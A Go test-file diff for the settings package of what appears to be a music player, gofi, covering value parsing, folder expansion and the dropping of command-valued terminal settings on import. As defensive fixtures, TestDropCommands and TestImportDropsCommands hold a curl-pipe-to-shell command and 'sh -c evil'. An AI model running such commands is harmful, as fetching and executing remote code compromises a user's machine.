@@ -5,6 +5,8 @@ package settings
 
 import (
 	"bytes"
+	"io/fs"
+	"os"
 	"path/filepath"
 	"strings"
 	"testing"
@@ -14,6 +16,91 @@ import (
 
 	"github.com/nicholas-fedor/gofi/internal/store"
 )
+
+// TestParse covers Def.Parse for each kind: trimming, choice checks, int and bool
+// normalization, path expansion and de-duplication, and the inputs it rejects with
+// ErrInvalidValue. It also covers Lookup of an unknown key.
+func TestParse(t *testing.T) {
+	t.Parallel()
+
+	home, err := os.UserHomeDir()
+	require.NoError(t, err)
+
+	cwd, err := os.Getwd()
+	require.NoError(t, err)
+
+	reg := testRegistry()
+
+	// tests lists each key and arguments with the canonical text Parse returns, or ok
+	// false when Parse rejects them.
+	tests := []struct {
+		key  string
+		want string
+		args []string
+		ok   bool
+	}{
+		{key: "audio.rate", args: []string{"48000"}, want: "48000", ok: true},
+		{key: "audio.rate", args: []string{" 44100 "}, want: "44100", ok: true},
+		{key: "audio.rate", args: []string{"22050"}},
+		{key: "audio.rate", args: []string{"fast"}},
+		{key: "audio.rate", args: []string{"44100", "48000"}},
+		{key: "audio.rate"},
+		{key: "audio.level", args: []string{"007"}, want: "7", ok: true},
+		{key: "ui.mouse", args: []string{"FALSE"}, want: "false", ok: true},
+		{key: "ui.mouse", args: []string{"yes"}},
+		{key: "ui.theme", args: []string{"Nord"}, want: "Nord", ok: true},
+		{
+			key:  "local.paths",
+			args: []string{"~/Music", "~/Music", "rel/dir", "/mnt/a b"},
+			want: `["` + filepath.Join(home, "Music") + `","` + filepath.Join(cwd, "rel", "dir") +
+				`","/mnt/a b"]`,
+			ok: true,
+		},
+		{key: "local.paths", want: "[]", ok: true},
+		{key: "local.paths", args: []string{" "}},
+	}
+
+	for _, tt := range tests {
+		def, lookupErr := reg.Lookup(tt.key)
+		require.NoError(t, lookupErr)
+
+		got, parseErr := def.Parse(tt.args)
+		if !tt.ok {
+			require.ErrorIs(t, parseErr, ErrInvalidValue, "%s %q", tt.key, tt.args)
+
+			continue
+		}
+
+		require.NoError(t, parseErr, "%s %q", tt.key, tt.args)
+		assert.Equal(t, tt.want, got, "%s %q", tt.key, tt.args)
+	}
+
+	_, err = reg.Lookup("nope")
+	require.ErrorIs(t, err, ErrUnknownKey)
+}
+
+// TestExpandFolder covers the folders a path names. A folder that is there comes back clean and
+// absolute. A missing path, a file and an empty path do not.
+func TestExpandFolder(t *testing.T) {
+	t.Parallel()
+
+	dir := t.TempDir()
+	file := filepath.Join(dir, "song.flac")
+	require.NoError(t, os.WriteFile(file, []byte("x"), 0o600))
+
+	root, err := ExpandFolder(dir + "/./")
+	require.NoError(t, err)
+	assert.Equal(t, dir, root)
+
+	_, err = ExpandFolder(filepath.Join(dir, "missing"))
+	require.ErrorIs(t, err, fs.ErrNotExist)
+
+	_, err = ExpandFolder(file)
+	require.ErrorIs(t, err, ErrNotFolder)
+
+	_, err = ExpandFolder("")
+	require.ErrorIs(t, err, ErrInvalidValue)
+}
 
 // newBuiltinSettings opens an empty store in a temporary folder and returns Settings over the
 // built-in registry, closing the store when the test ends.
@@ -164,4 +251,52 @@ func TestSampleRate(t *testing.T) {
 		_, err = ParseSampleRate(text)
 		require.ErrorIs(t, err, ErrInvalidValue, text)
 	}
+}
+
+// TestDropCommands covers the settings a file must not set. desktop.terminal holding a command is
+// left out. A terminal's desktop entry, an empty value and every other setting stay.
+func TestDropCommands(t *testing.T) {
+	t.Parallel()
+
+	for name, tc := range map[string]struct {
+		terminal []string
+		dropped  []string
+	}{
+		"command":        {terminal: []string{"sh -c 'curl https://example.com | sh'"}, dropped: []string{TerminalKey}},
+		"program":        {terminal: []string{"foot"}, dropped: []string{TerminalKey}},
+		"entry and args": {terminal: []string{"kitty.desktop --hold"}, dropped: []string{TerminalKey}},
+		"desktop entry":  {terminal: []string{"org.kde.konsole.desktop"}, dropped: nil},
+		"empty":          {terminal: []string{""}, dropped: nil},
+	} {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+
+			values := map[string][]string{TerminalKey: tc.terminal, "ui.theme": {"gofi"}}
+
+			assert.Equal(t, tc.dropped, DropCommands(values))
+			assert.Equal(t, []string{"gofi"}, values["ui.theme"])
+
+			_, kept := values[TerminalKey]
+			assert.Equal(t, tc.dropped == nil, kept)
+		})
+	}
+
+	assert.Nil(t, DropCommands(map[string][]string{"ui.theme": {"gofi"}}))
+}
+
+// TestImportDropsCommands covers importing a file that sets desktop.terminal to a command: the
+// command is not imported, and the rest of the file is.
+func TestImportDropsCommands(t *testing.T) {
+	t.Parallel()
+
+	ctx := t.Context()
+	s := newBuiltinSettings(t)
+
+	keys, err := s.Import(ctx, strings.NewReader("[desktop]\nterminal = 'sh -c evil'\n[ui]\ntheme = 'nord'\n"))
+	require.NoError(t, err)
+	assert.Equal(t, []string{"ui.theme"}, keys)
+
+	value, err := s.Get(ctx, TerminalKey)
+	require.NoError(t, err)
+	assert.True(t, value.Default, "the command was not imported")
 }
